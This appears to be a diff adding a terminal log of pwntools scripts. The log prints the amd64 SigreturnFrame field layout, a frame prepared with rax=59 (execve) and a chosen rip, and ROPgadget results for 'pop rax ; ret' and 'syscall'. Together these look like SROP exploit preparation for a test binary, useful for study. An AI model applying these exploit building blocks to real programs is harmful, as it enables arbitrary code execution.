@@ -1,0 +1,60 @@
+==============================================================================
+ pwntools amd64 SigreturnFrame 字段布局  date=2026-12-10 20:33:41 CST
+ python3: Python 3.10.12
+==============================================================================
+$ python3 src/inspect_frame.py
+pwntools = 4.15.1
+len(SigreturnFrame) = 304 0x130
+
+内核 rt_sigframe / ucontext 视角的字段偏移表:
+  +0x000  uc_flags
+  +0x008  &uc
+  +0x010  uc_stack.ss_sp
+  +0x018  uc_stack.ss_flags
+  +0x020  uc_stack.ss_size
+  +0x028  r8
+  +0x030  r9
+  +0x038  r10
+  +0x040  r11
+  +0x048  r12
+  +0x050  r13
+  +0x058  r14
+  +0x060  r15
+  +0x068  rdi
+  +0x070  rsi
+  +0x078  rbp
+  +0x080  rbx
+  +0x088  rdx
+  +0x090  rax
+  +0x098  rcx
+  +0x0a0  rsp
+  +0x0a8  rip
+  +0x0b0  eflags
+  +0x0b8  csgsfs
+  +0x0c0  err
+  +0x0c8  trapno
+  +0x0d0  oldmask
+  +0x0d8  cr2
+  +0x0e0  &fpstate
+  +0x0e8  __reserved
+  +0x128  sigmask
+
+设置 rax=59, rdi=0x404060, rip=0x4011c9 后，frame 中的字节:
+  +0x068 rdi    = 0x404060  (bytes 60 40 40 00 00 00 00 00)
+  +0x070 rsi    = 0x0  (bytes 00 00 00 00 00 00 00 00)
+  +0x088 rdx    = 0x0  (bytes 00 00 00 00 00 00 00 00)
+  +0x090 rax    = 0x3b  (bytes 3b 00 00 00 00 00 00 00)
+  +0x0a0 rsp    = 0x0  (bytes 00 00 00 00 00 00 00 00)
+  +0x0a8 rip    = 0x4011c9  (bytes c9 11 40 00 00 00 00 00)
+
+srop.py = /usr/local/lib/python3.10/dist-packages/pwnlib/rop/srop.py
+
+$ python3 src/exp/frame_defaults.py
+== SigreturnFrame 默认非零字段 ==
+  +0x0b8 csgsfs       = 0x33
+
+== ROPgadget 搜索 syscall 相关 gadget ==
+0x0000000000401179 : pop rax ; ret
+0x0000000000401176 : syscall
+
+== 完整 gadget 数量 == 56
